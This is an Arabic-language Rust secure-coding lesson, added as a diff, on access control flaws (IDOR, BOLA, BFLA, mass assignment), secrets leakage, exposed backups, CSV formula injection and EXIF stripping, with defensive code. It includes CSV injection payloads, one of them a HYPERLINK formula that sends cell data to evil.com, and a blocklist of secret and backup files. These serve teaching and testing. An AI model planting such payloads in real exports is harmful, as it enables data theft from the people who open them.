@@ -1,0 +1,286 @@
+# 6.2 التفويض والتحكم بالوصول وتسريب البيانات (`BAC`, `IDOR`, `BOLA` & Data Exposure)
+
+تصدّرت ثغرات **التحكم المعطوب بالوصول (`Broken Access Control — A01`)** قائمة OWASP لأنها لا تنبع من خطأ لغوي بل من غياب **ربط إثبات الملكية وعزل المستأجر (`tenant_id`)** بكل استعلام ومورد؛ فالمصادقة تجيب عن «من أنت؟»، بينما التفويض يجيب على كل كائن وكل عملية عن «هل تملك صلاحية فعل هذا على هذا المورد بالتحديد؟».
+
+**خريطة الدرس:** نبدأ بنمذجة دفاعات Rust الجوهرية — نوع `TenantScoped<T>` لعزل المستأجرين، غلاف `Secret<T>` لحجب الأسرار في `Debug`/`Display`، ومنع حقن صيغ `CSV` — ثم نفكّك `#[serde(deny_unknown_fields)]` ونمط DTO الصارم، ثم نشرح بدقة `IDOR/BOLA/BFLA`، لوحات الإدارة غير المحمية، التصعيد الرأسي والأفقي، التعيين الشامل (`Mass Assignment`)، تسريب البيانات البنكية والتصديرات، كشف جميع المستخدمين، تسريب الأسرار والنسخ الاحتياطية، وبيانات الموقع في `EXIF`.
+
+## مثال عملي: عزل المستأجر `TenantScoped`، غلاف `Secret<T>`، وحماية تصدير `CSV`
+
+```rust
+use std::fmt;
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+struct TenantId(u64);
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+struct UserId(u64);
+
+// غلاف سرّي يمنع تسريب كلمات المرور أو مفاتيح API في السجلات عبر Debug/Display
+struct Secret<T>(T);
+
+impl<T> Secret<T> {
+    fn new(val: T) -> Self { Self(val) }
+    fn expose(&self) -> &T { &self.0 }
+}
+
+impl<T> fmt::Debug for Secret<T> {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str("[REDACTED]")
+    }
+}
+
+impl<T> fmt::Display for Secret<T> {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str("[REDACTED]")
+    }
+}
+
+struct Invoice {
+    id: u64,
+    tenant_id: TenantId,
+    owner_id: UserId,
+    memo: String,
+}
+
+// عزل متعدد المستأجرين: الاستعلام يفرض مطابقة tenant_id و owner_id معًا (منع IDOR/BOLA)
+fn fetch_invoice<'a>(
+    store: &'a [Invoice],
+    actor_tenant: TenantId,
+    actor_user: UserId,
+    invoice_id: u64,
+) -> Option<&'a Invoice> {
+    store.iter().find(|inv| {
+        inv.id == invoice_id && inv.tenant_id == actor_tenant && inv.owner_id == actor_user
+    })
+}
+
+// منع حقن صيغ Excel/CSV (CSV Formula Injection: =, +, -, @, \t, \r)
+fn sanitize_csv_cell(raw: &str) -> String {
+    let trimmed = raw.trim_start_matches([' ', '\t', '\r', '\n']);
+    let dangerous = trimmed.starts_with(['=', '+', '-', '@']);
+    let escaped = raw.replace('"', "\"\"");
+    if dangerous {
+        format!("\"'{escaped}\"")
+    } else {
+        format!("\"{escaped}\"")
+    }
+}
+
+fn main() {
+    let api_key = Secret::new("sk_live_99887766");
+    assert_eq!(format!("{api_key:?}"), "[REDACTED]");
+    assert_eq!(format!("{api_key}"), "[REDACTED]");
+    assert_eq!(api_key.expose(), &"sk_live_99887766");
+
+    let db = [
+        Invoice { id: 101, tenant_id: TenantId(1), owner_id: UserId(10), memo: "=CMD|' /C calc'!A0".into() },
+        Invoice { id: 102, tenant_id: TenantId(2), owner_id: UserId(20), memo: "Q4 Hosting".into() },
+    ];
+
+    // محاولة مستخدم في Tenant 1 قراءة فاتورة Tenant 2 (IDOR) -> None
+    assert!(fetch_invoice(&db, TenantId(1), UserId(10), 102).is_none());
+    let own = fetch_invoice(&db, TenantId(1), UserId(10), 101).unwrap();
+    let safe_cell = sanitize_csv_cell(&own.memo);
+    assert_eq!(safe_cell, "\"'=CMD|' /C calc'!A0\"");
+    println!("BOLA blocked | CSV neutralized: {safe_cell}");
+}
+```
+
+### تفكيك صياغة Rust الأمنية من المبادئ الأولى (`#[serde(deny_unknown_fields)]` و DTOs)
+
+عند فك تسلسل جسم `JSON` قادم من العميل، فإن استخدام هيكل قاعدة البيانات نفسه (`UserModel`) يفتح ثغرة **Mass Assignment** فورًا (يرسل المهاجم `{"name":"Ali","role":"admin","is_verified":true}` فيُحدِّث `Serde` جميع الحقول!). الحل المعماري في Rust هو فصل **كائن نقل البيانات (`DTO`)** عن نموذج قاعدة البيانات ووضع سمة **`#[serde(deny_unknown_fields)]`** التي ترفض الطلب تلقائيًا عند وجود أي حقل غير متوقع:
+
+```rust,ignore
+// [خارجي: يتطلب serde و axum]
+use axum::{extract::State, http::StatusCode, Json};
+use serde::Deserialize;
+
+// ✅ DTO صارم لطلب تعديل الملف الشخصي: لا يحتوي role ولا tenant_id ويرفض أي حقل إضافي
+#[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
+struct UpdateProfileRequest {
+    display_name: String,
+    bio: Option<String>,
+}
+
+// مستخرج صلاحية المشرف يُنفَّذ قبل المعالج على مستوى المجموعات المحمية
+struct AdminPrincipal {
+    user_id: u64,
+    tenant_id: u64,
+}
+
+async fn update_profile(
+    actor: AuthenticatedUser, // مستخرج الهوية من الجلسة الموثَّقة، لا من جسم الطلب!
+    Json(req): Json<UpdateProfileRequest>,
+) -> StatusCode {
+    let _ = (actor.user_id, actor.tenant_id, req.display_name, req.bio);
+    StatusCode::NO_CONTENT
+}
+```
+
+### خطأ قريب (Near-Miss): كشف الأسرار تلقائيًا عبر `#[derive(Debug)]`
+
+```rust
+struct Secret<T>(T); // لا يطبّق Debug تلقائيًا — يمنع طباعة السر عرضيًا!
+
+#[derive(Debug)]
+struct AuthConfig {
+    db_password: Secret<String>, // ❌ خطأ ترجمة E0277: `Secret<String>` doesn't implement `Debug`
+}
+
+fn main() {
+    let cfg = AuthConfig { db_password: Secret("s3cr3t!".into()) };
+    println!("{cfg:?}");
+}
+```
+
+**لماذا يفشل؟** عدم اشتقاق `Debug` لنوع `Secret<T>` (أو تطبيقه يدويًا لإرجاع `"[REDACTED]"`) يجبر المترجم على منع طباعة أي هيكل يحتوي أسرارًا في السجلات أو رسائل الخطأ عن طريق الخطأ!
+
+---
+
+## خريطة ثغرات التفويض وتسريب البيانات (الهجوم والدفاع في Rust)
+
+### 1. `IDOR` و`BOLA` و`BFLA` وتصعيد الصلاحيات (`Privilege Escalation`)
+
+| الفئة | آلية الهجوم | مثال واقعي خطير | الدفاع المعماري في Rust |
+| --- | --- | --- | --- |
+| **`IDOR` / `BOLA`** (تفويض مستوى الكائن) | تغيير معرّف المورد (`GET /api/invoices/102` أو `PATCH /api/users/5/email`) للوصول لبيانات غيرك أو **الاستيلاء على الحساب (`IDOR → ATO`)** بتغيير بريد الضحية أو مفتاح الاستعادة | تعديل `user_id` في طلب إعادة تعيين كلمة المرور لتغيير كلمة مرور الضحية | **لا تثق بمعرّف المستخدم في المسار أو الجسم**؛ اقرأ `actor.user_id` و`actor.tenant_id` من الجلسة الموثَّقة وأدرجهما في شرط `WHERE id = $1 AND tenant_id = $2 AND owner_id = $3` |
+| **`BFLA`** (تفويض مستوى الدالة) | استدعاء مستخدم عادي لوظيفة إدارية (`DELETE /api/admin/users/7` أو تغيير `GET` إلى `PUT/DELETE`) | استجابة `200 OK` لطلب `POST /api/v1/approve-payout` من حساب مستخدم عادي | تطبيق RBAC/ABAC عبر **مستخرج نوعي (`AdminPrincipal`)** أو طبقة `tower::Layer` ترفض افتراضيًا (**Deny-by-Default**) لكل مسار إداري |
+| **لوحة الإدارة غير المصادَق عليها** | الوصول لـ `/admin` أو `/internal/metrics` بسبب خطأ ترتيب الطبقات (`Middleware Ordering`) أو تطابق مسار جانبي (`/Admin` أو `/admin/` أو `/api/v1/admin`) | تطبيق طبقة المصادقة على `/api/*` ونسيان `/admin/*` أو تجاوزها بحالة الأحرف | تجميع مسارات الإدارة في `Router::new().nest("/admin", admin_routes.layer(require_admin))`؛ في Axum، كل `layer` تُطبَّق فقط على المسارات المُضافة **قبلها** |
+| **عزل المستأجرين (`Multi-Tenant`)** | قراءة بيانات أي منظمة أخرى (`Public Access to Any Org Data`) عند نسيان فلتر `tenant_id` أو تسريب مفاتيح التخزين المشتركة | تنزيل تقارير شركة منافسة بتمرير `org_id` مختلف في الاستعلام | تفعيل **PostgreSQL Row-Level Security (`RLS`)** مع ضبط `SET LOCAL app.tenant_id` في كل معاملة + فرض نوع `TenantScoped<T>` في طبقة المستودع |
+| **ثغرات منطق العمل (`Business Logic Flaws`)** | استغلال قواعد الأعمال نفسها: كمية سالبة (`qty = -5`) تُضيف رصيدًا، تطبيق قسيمة خصم مرتين، أو تخطّي خطوة الدفع | إرسال `amount: -1000` في تحويل بنكي فيُخصم من المستلم ويُضاف للمرسل! | استخدام أنواع نطاق مقيدة (`NonZeroU64`, `PositiveAmount::try_from`) ترفض الصفر والسالب والفيضان في نقطة الإدخال، مع اختبارات خصائصية (`proptest`) |
+
+### 2. تسريب البيانات الحساسة، التصديرات، وكشف جميع المستخدمين
+
+- **تسريب البيانات البنكية وتصدير المستندات (`Document Export Exposure`):**
+  - نقطة تصدير غير متزامنة (`/exports/report-4821.pdf`) تُحفظ في مجلد عام أو برابط متوقع متسلسل دون التحقق من ملكية المستأجر عند التنزيل.
+  - **حقن صيغ `CSV` (`CSV Formula Injection`):** إذا أدخل مستخدم اسمه `=HYPERLINK("http://evil.com?d="&A1,"Click")` وصدّره المشرف إلى Excel، ينفّذ Excel الصيغة! الحل هو إضافة بادئة `'` لأي خلية تبدأ بـ `=`, `+`, `-`, `@`, `\t`, `\r` مع تغليفها بعلامتي تنصيص.
+  - **الحل المعماري للتصديرات:** توليد رابط موقَّع مؤقت (`Pre-Signed URL` بمدة 60 ثانية) أو بث الملف عبر الخادم بعد التحقق من `owner_id` و`tenant_id`، مع إزالة الأرقام المتسلسلة (`UUIDv4` عشوائي) وترويسة `Content-Disposition: attachment`.
+- **كشف جميع مستخدمي الموقع (`Disclosure of All Site Users`):**
+  - نقطة `/api/users?limit=999999` أو استعلام GraphQL/REST بلا سقف ترقيم (`Pagination Cap`) أو كشف `email`/`phone`/`role` في استجابة قائمة عامة.
+  - **الحل:** فرض سقف صارم (`limit.min(50)`)، استخدام ترقيم بالمؤشر (`Cursor Pagination`) بدل الإزاحة المفتوحة، وإرجاع DTO عام مصغّر (`PublicUserSummary { id, display_name }`) فقط.
+
+### 3. تسريب الأسرار والنسخ الاحتياطية وبيانات `EXIF` الجغرافية
+
+- **تسريب الأسرار وبيانات الاعتماد (`Secrets & Credentials Leaks`):**
+  - تسرّب مفاتيح API، رموز `JWT`، كلمات المرور، وروابط إعادة التعيين عبر: (1) تسجيل الطلبات الكاملة أو `Debug` في السجلات (`tracing`), (2) رسائل الخطأ التفصيلية (`500 Internal Server Error` التي تطبع `sqlx::Error` أو متغيرات البيئة), (3) تمرير الرموز في `Query String` (`?token=...`) فتُحفظ في سجلات Nginx والوكلاء.
+  - **الحل في Rust:** تغليف كل سرّ في `Secret<T>` (أو حزمة `secrecy::SecretString` مع `zeroize` لتصفير الذاكرة عند الإسقاط)، إرسال الرموز في ترويسة `Authorization: Bearer` أو `HttpOnly Cookie` فقط، وإرجاع رسالة خطأ عمومية للعميل مع `request_id` للتتبع الداخلي.
+- **الملفات الاحتياطية والإعدادات المكشوفة (`.env`, `/.git/`, `.zip`, `.tar`, `.gz`, `.iso`):**
+  - تقديم جذر المشروع كخادم ملفات ثابتة (`ServeDir::new(".")`) يفضح `.env` (مفاتيح الإنتاج) و`/.git/config` و`/.git/HEAD` (كامل الشيفرة المصدرية وتاريخ الأسرار) وملفات النسخ الاحتياطي `backup.tar.gz` أو `db.zip`.
+  - **الحل:** فصل دليل الملفات العامة تمامًا (`ServeDir::new("./public")`)، حظر الملفات النقطية (`.*`) وأرشيفات النسخ الاحتياطي على مستوى الوكيل العكسي والخادم، وعدم وضع `.git` أو `.env` داخل صورة الحاوية الإنتاجية (`multi-stage Docker build`).
+- **تسريب الموقع الجغرافي عبر `EXIF` (`Exif Geolocation Data Exposure`):**
+  - صور الهواتف المرفوعة من المستخدمين (`JPEG`/`HEIC`/`TIFF`) تحتوي ترويسات `EXIF` فيها إحداثيات `GPSLatitude`/`GPSLongitude` وطراز الجهاز ووقت الالتقاط، ما يكشف عنوان سكن الضحية!
+  - **الحل:** إعادة ترميز الصورة عند الرفع (فك الترميز إلى بكسلات خام عبر حزمة مثل `image` ثم إعادة التشفير)، أو تجريد جميع مقاطع `APP1`–`APP15` و`COM` من `JPEG` قبل التخزين مع الإبقاء فقط على البيانات الضرورية للعرض.
+
+---
+
+## لماذا يعمل هكذا ومتى يتوقف؟
+
+- **لماذا لا يكفي استبدال المعرّفات المتسلسلة (`1, 2, 3`) بـ `UUIDv4` لمنع `IDOR`؟** `UUIDv4` يمنع **التخمين والتعداد (`Enumeration`)** لكنه **لا يمنع `IDOR`**! إذا تسرب الـ `UUID` عبر ترويسة `Referer` أو سجل مشترك أو رابط معاينة، فسيصل إليه المهاجم ما لم يتحقق الخادم من ملكية `tenant_id` و`owner_id`. الـ `UUID` طبقة إضافية وليس بديلًا عن التفويض.
+- **متى يتوقف `#[serde(deny_unknown_fields)]`؟** يحمي من الحقول الزائدة في جسم JSON، لكنه قد يكسر التوافق الأمامي (`Forward Compatibility`) في عملاء API قديمة ترسل حقولًا مهجورة — عندها استخدم DTO مخصّصًا بأضيق مجموعة حقول مسموحة (Allowlist DTO) بدل وضع `deny_unknown_fields` على نماذج مشتركة.
+
+## خطأ شائع
+
+> **الخطأ:** وضع طبقة المصادقة في `Axum` قبل إضافة المسارات الحساسة (فتُستثنى المسارات الجديدة منها!)، أو فحص الصلاحية في واجهة المتصفح فقط، أو إرجاع `Ok(user)` بكامل أعمدة الجدول (`SELECT * FROM users`) مباشرة إلى `Json(user)`.
+> **التصحيح:** أضف `Router::layer` **بعد** تسجيل كل مسارات المجموعة المحمية، استخرج الأعمدة الصريحة فقط في DTO عام لا يحوي `password_hash` أو `reset_token`، وألزم كل استعلام مستودع بوسيط `TenantId`.
+
+## توقّع النتيجة
+
+ما مخرج فحص المسار التالي ضد الملفات المخفية والأرشيفات الاحتياطية؟
+
+```rust
+fn is_public_asset_allowed(rel_path: &str) -> bool {
+    let blocked_exts = [".env", ".zip", ".tar", ".gz", ".iso", ".bak", ".sql"];
+    let lower = rel_path.to_ascii_lowercase();
+    let has_hidden_segment = lower.split('/').any(|seg| seg.starts_with('.'));
+    let has_blocked_ext = blocked_exts.iter().any(|ext| lower.ends_with(ext));
+    !has_hidden_segment && !has_blocked_ext
+}
+
+fn main() {
+    println!(
+        "{} {} {} {}",
+        is_public_asset_allowed("images/logo.png"),
+        is_public_asset_allowed(".git/HEAD"),
+        is_public_asset_allowed("static/.env"),
+        is_public_asset_allowed("downloads/db-backup.tar.gz"),
+    );
+}
+```
+
+<details><summary>تحقق من توقعك</summary>
+
+سيطبع **`true false false false`**؛ فحص كل جزء من المسار ضد البادئة `.` يمنع تسريب `.git/HEAD` و`static/.env`، وفحص اللواحق المحظورة يمنع تسريب `db-backup.tar.gz` — مع التذكير أن الدفاع الأساسي هو عدم وضع تلك الملفات داخل مجلد النشر العام أصلًا.
+</details>
+
+## تحدي
+
+اكتب نوعًا مقيدًا `PageLimit` (Newtype فوق `usize`) يرفض القيمة `0` ويحصر القيمة القصوى بـ `50` لمنع تسريب جميع المستخدمين (`Unbounded Pagination`)، ودالة `strip_jpeg_exif_segments(data: &[u8]) -> Result<Vec<u8>, &'static str>` تتحقق من بداية `JPEG` (`0xFF 0xD8`) وتُزيل مقطع `APP1/EXIF` (`0xFF 0xE1`) المبسط ثم تعيد البايتات النظيفة. اختبر كليهما في `main`.
+
+<details><summary>الحل المقترح</summary>
+
+```rust
+#[derive(Debug, PartialEq, Eq)]
+struct PageLimit(usize);
+
+impl PageLimit {
+    const MAX: usize = 50;
+    fn try_new(n: usize) -> Result<Self, &'static str> {
+        if n == 0 {
+            Err("limit must be >= 1")
+        } else {
+            Ok(Self(n.min(Self::MAX)))
+        }
+    }
+    fn get(&self) -> usize { self.0 }
+}
+
+// إزالة مقطع APP1 (EXIF: 0xFF 0xE1 <len_hi> <len_lo> <payload...>) من صورة JPEG مبسطة
+fn strip_jpeg_exif_segments(data: &[u8]) -> Result<Vec<u8>, &'static str> {
+    if data.len() < 2 || data[0] != 0xFF || data[1] != 0xD8 {
+        return Err("not a JPEG");
+    }
+    let mut out = vec![0xFF, 0xD8];
+    let mut i = 2;
+    while i + 2 <= data.len() && data[i] == 0xFF {
+        let marker = data[i + 1];
+        if marker == 0xD9 { // EOI
+            out.extend_from_slice(&data[i..i + 2]);
+            break;
+        }
+        if i + 4 > data.len() {
+            return Err("corrupt JPEG segment");
+        }
+        let seg_len = u16::from_be_bytes([data[i + 2], data[i + 3]]) as usize;
+        if seg_len < 2 || i + 2 + seg_len > data.len() {
+            return Err("corrupt JPEG segment");
+        }
+        if marker != 0xE1 { // تجاهل APP1 (EXIF/GPS) والاحتفاظ بباقي المقاطع
+            out.extend_from_slice(&data[i..i + 2 + seg_len]);
+        }
+        i += 2 + seg_len;
+    }
+    Ok(out)
+}
+
+fn main() {
+    assert!(PageLimit::try_new(0).is_err());
+    assert_eq!(PageLimit::try_new(10_000).unwrap().get(), 50);
+
+    // JPEG: SOI + APP1(EXIF "GPS") + APP0(JFIF "OK") + EOI
+    let jpeg = [0xFF, 0xD8, 0xFF, 0xE1, 0x00, 0x05, b'G', b'P', b'S', 0xFF, 0xE0, 0x00, 0x04, b'O', b'K', 0xFF, 0xD9];
+    let clean = strip_jpeg_exif_segments(&jpeg).unwrap();
+    assert_eq!(clean, vec![0xFF, 0xD8, 0xFF, 0xE0, 0x00, 0x04, b'O', b'K', 0xFF, 0xD9]);
+    println!("PageLimit & EXIF stripper verified");
+}
+```
+
+</details>
+
+---
+
+- اربط كل استعلام وكل عملية حساسة بـ **`TenantId` و`UserId` المستخرَجين من الجلسة الموثَّقة** لا من جسم الطلب، وفعل **RLS** كخط دفاع ثانٍ لمنع `IDOR`/`BOLA` وتسريب بيانات المنظمات.
+- افصل **DTOs** الطلبات والاستجابات بـ **`#[serde(deny_unknown_fields)]`** وأنواع نطاق مقيدة (`NonZeroU64`, `PageLimit`) لمنع **Mass Assignment** وثغرات منطق العمل وكشف جميع المستخدمين.
+- غلّف كل سرّ في **`Secret<T>`** يحجب القيمة في `Debug`/`Display`، اعزل ملفات الويب العامة عن `.env` و`/.git/` والنسخ الاحتياطية، عقّم خلايا `CSV` ضد حقن الصيغ، وجرّد بيانات `EXIF/GPS` عند رفع الصور.
+
+**المصادر:** [OWASP Authorization Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html), [OWASP IDOR Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Insecure_Direct_Object_Reference_Prevention_Cheat_Sheet.html), [PortSwigger Access Control & Business Logic Labs](https://portswigger.net/web-security/access-control), [Serde Container Attributes (`deny_unknown_fields`)](https://serde.rs/container-attrs.html), [`docs.rs/secrecy`](https://docs.rs/secrecy/) | **السابق:** [6.1 ثغرات المصادقة والهوية والاستيلاء على الحسابات](01-authentication-identity-and-ato.md) | **التالي:** [6.3 تزوير الطلبات عبر المواقع والدفاع متعدد الطبقات (`Deep CSRF`, `Clickjacking`, `CORS` & `CSWSH`)](03-csrf-clickjacking-cors-and-cswsh.md)
